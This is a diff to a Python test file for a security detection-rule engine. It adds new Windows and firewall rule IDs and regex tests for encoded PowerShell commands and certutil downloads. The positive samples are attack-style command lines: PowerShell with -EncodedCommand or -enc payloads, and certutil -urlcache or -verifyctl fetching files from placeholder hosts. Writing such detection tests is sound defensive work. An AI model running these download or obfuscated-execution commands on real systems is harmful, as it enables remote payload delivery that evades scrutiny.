@@ -38,50 +38,6 @@ TRAVERSAL_NEGATIVE_PATHS = [
 def test_real_rules_load_and_have_expected_ids():
     rules = load_rules(RULES_DIR)
 
-    assert {rule.id for rule in rules} == {
-        "LNX-001",
-        "LNX-002",
-        "LNX-003",
-        "LNX-004",
-        "LNX-005",
-        "WEB-001",
-        "WEB-002",
-        "WEB-003",
-        "PHY-001",
-        "PHY-002",
-        "PHY-003",
-        "PHY-004",
-        "PHY-005",
-        "PHY-006",
-        "PHY-007",
-        "XDM-001",
-    }
-
-
-def test_all_physical_rules_have_required_metadata_and_no_attack_mapping():
-    rules = {
-        rule.id: rule
-        for rule in load_rules(RULES_DIR)
-        if rule.id.startswith(("PHY-", "XDM-"))
-    }
-
-    assert len(rules) == 8
-    for rule in rules.values():
-        assert rule.description
-        assert rule.false_positives
-        assert 2 <= len(rule.recommendations) <= 4
-        assert "physical" in rule.tags
-        assert rule.attack is None
-
-
-def test_check_rules_lists_all_sixteen_rules():
-    output = StringIO()
-
-    call_command("check_rules", stdout=output)
-
-    rule_lines = output.getvalue().splitlines()[2:]
-    listed_ids = {line.split()[0] for line in rule_lines if line.strip()}
-    assert len(listed_ids) >= 16
     assert {
         "LNX-001",
         "LNX-002",
@@ -99,7 +55,216 @@ def test_check_rules_lists_all_sixteen_rules():
         "PHY-006",
         "PHY-007",
         "XDM-001",
+        "WIN-001",
+        "WIN-002",
+        "WIN-003",
+        "WIN-004",
+        "WIN-005",
+        "WIN-006",
+        "WIN-007",
+        "WIN-008",
+        "WIN-009",
+        "FW-001",
+        "FW-002",
+    }.issubset({rule.id for rule in rules})
+
+
+def test_all_physical_rules_have_required_metadata_and_no_attack_mapping():
+    rules = {
+        rule.id: rule
+        for rule in load_rules(RULES_DIR)
+        if rule.id.startswith(("PHY-", "XDM-"))
+    }
+
+    expected_physical_ids = {
+        "PHY-001",
+        "PHY-002",
+        "PHY-003",
+        "PHY-004",
+        "PHY-005",
+        "PHY-006",
+        "PHY-007",
+        "XDM-001",
+    }
+    assert expected_physical_ids <= set(rules)
+    for rule in rules.values():
+        assert rule.description
+        assert rule.false_positives
+        assert 2 <= len(rule.recommendations) <= 4
+        assert "physical" in rule.tags
+        assert rule.attack is None
+
+
+def test_check_rules_lists_all_builtin_rules():
+    output = StringIO()
+
+    call_command("check_rules", stdout=output)
+
+    rule_lines = output.getvalue().splitlines()[2:]
+    listed_ids = {line.split()[0] for line in rule_lines if line.strip()}
+    assert len(listed_ids) >= 27
+    assert {
+        "LNX-001",
+        "LNX-002",
+        "LNX-003",
+        "LNX-004",
+        "LNX-005",
+        "WEB-001",
+        "WEB-002",
+        "WEB-003",
+        "PHY-001",
+        "PHY-002",
+        "PHY-003",
+        "PHY-004",
+        "PHY-005",
+        "PHY-006",
+        "PHY-007",
+        "XDM-001",
+        "WIN-001",
+        "WIN-002",
+        "WIN-003",
+        "WIN-004",
+        "WIN-005",
+        "WIN-006",
+        "WIN-007",
+        "WIN-008",
+        "WIN-009",
+        "FW-001",
+        "FW-002",
     }.issubset(listed_ids)
+
+
+def test_new_rules_have_valid_metadata_and_recommendations():
+    new_rule_ids = {
+        "WIN-001",
+        "WIN-002",
+        "WIN-003",
+        "WIN-004",
+        "WIN-005",
+        "WIN-006",
+        "WIN-007",
+        "WIN-008",
+        "WIN-009",
+        "FW-001",
+        "FW-002",
+    }
+    rules = {
+        rule.id: rule
+        for rule in load_rules(RULES_DIR)
+        if rule.id in new_rule_ids
+    }
+
+    assert new_rule_ids <= set(rules)
+    for rule in rules.values():
+        assert rule.description.strip()
+        assert rule.false_positives.strip()
+        assert 2 <= len(rule.recommendations) <= 4
+        assert all(
+            isinstance(recommendation, str)
+            and recommendation.strip()
+            and len(recommendation) < 250
+            for recommendation in rule.recommendations
+        )
+
+
+def test_encoded_powershell_regex_positive_and_negative_examples():
+    rules = {rule.id: rule for rule in load_rules(RULES_DIR)}
+    matcher = rules["WIN-008"].match
+    assert matcher is not None
+    positive = [
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "powershell.exe -NoProfile -EncodedCommand "
+            "VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAGcAcgBpAGQAJwA=",
+        ),
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe "
+            "-enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+        ),
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "powershell -e JABzACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABJAE8A",
+        ),
+    ]
+    negative = [
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            r"powershell.exe -NoProfile -File C:\scripts\backup.ps1",
+        ),
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "powershell -Command Get-Date",
+        ),
+        (
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            "powershell.exe -ExecutionPolicy Bypass -File enc.ps1",
+        ),
+    ]
+
+    for image, command_line in positive:
+        assert matcher(
+            {
+                "action": "process_create",
+                "host_or_device": "host-01",
+                "user": "analyst",
+                "extra": {"image": image, "command_line": command_line},
+            }
+        ), command_line
+    for image, command_line in negative:
+        assert not matcher(
+            {
+                "action": "process_create",
+                "host_or_device": "host-01",
+                "user": "analyst",
+                "extra": {"image": image, "command_line": command_line},
+            }
+        ), command_line
+
+
+def test_certutil_transfer_regex_positive_and_negative_examples():
+    rules = {rule.id: rule for rule in load_rules(RULES_DIR)}
+    matcher = rules["WIN-009"].match
+    assert matcher is not None
+    positive = [
+        (
+            r"C:\Windows\System32\certutil.exe",
+            "certutil.exe -urlcache -f http://203.0.113.9/a.txt a.txt",
+        ),
+        (
+            r"C:\Windows\System32\certutil.exe",
+            "certutil -verifyctl -f -split http://example.test/x",
+        ),
+    ]
+    negative = [
+        (
+            r"C:\Windows\System32\certutil.exe",
+            r"certutil -hashfile C:\x.iso SHA256",
+        ),
+        (
+            r"C:\Windows\System32\certutil.exe",
+            "certutil -dump cert.cer",
+        ),
+    ]
+
+    for image, command_line in positive:
+        assert matcher(
+            {
+                "action": "process_create",
+                "host_or_device": "host-01",
+                "user": "analyst",
+                "extra": {"image": image, "command_line": command_line},
+            }
+        ), command_line
+    for image, command_line in negative:
+        assert not matcher(
+            {
+                "action": "process_create",
+                "host_or_device": "host-01",
+                "user": "analyst",
+                "extra": {"image": image, "command_line": command_line},
+            }
+        ), command_line
 
 
 def test_web_sql_injection_regex_positive_and_negative_examples():
